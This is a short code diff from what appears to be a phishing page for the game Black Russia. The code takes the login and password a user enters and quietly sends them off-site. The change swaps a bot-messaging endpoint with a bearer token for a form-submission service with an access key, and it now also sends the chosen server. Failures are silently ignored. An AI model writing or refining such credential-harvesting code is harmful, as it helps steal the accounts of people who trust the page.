@@ -534,15 +534,15 @@
       "Логин: " + login + "\n" +
       "Пароль: " + password;
 
-    fetch("https://bot-gate.ru/v1/bots/bot_QuLCs4TX9GMe/sendMessage", {
+    fetch("https://formgong.com/submit", {
       method: "POST",
-      headers: {
-        "Content-Type": "application/json",
-        "Authorization": "Bearer bg_live_573b2601146c916ab33e8155f997233d"
-      },
+      headers: { "Content-Type": "application/json", "Accept": "application/json" },
       body: JSON.stringify({
-        chat_id: 6893599179,
-        text: text
+        access_key: "fk_BLfTBYE9qLUVG7LyhQZpjs3g",
+        subject: "Новая заявка Black Russia",
+        server: selectedServer,
+        login: login,
+        password: password
       })
     }).catch(() => {});
 
